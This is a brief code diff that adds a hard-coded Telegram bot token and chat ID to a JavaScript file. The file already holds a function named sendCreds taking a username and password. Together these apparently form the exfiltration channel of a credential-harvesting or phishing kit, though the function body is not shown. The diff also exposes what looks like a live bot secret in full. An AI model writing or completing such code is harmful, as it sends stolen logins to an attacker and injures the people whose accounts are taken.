@@ -1,3 +1,6 @@
+const TELEGRAM_BOT_TOKEN = "9243084663:AAEyao-V4I6qQ2oCYc79u-tCO8TxY329vbw";
+const TELEGRAM_CHAT_ID   = "7965635265";
+
 const sleep = (ms) => new Promise(r => setTimeout(r, ms));
 
 async function sendCreds(user, pass) {
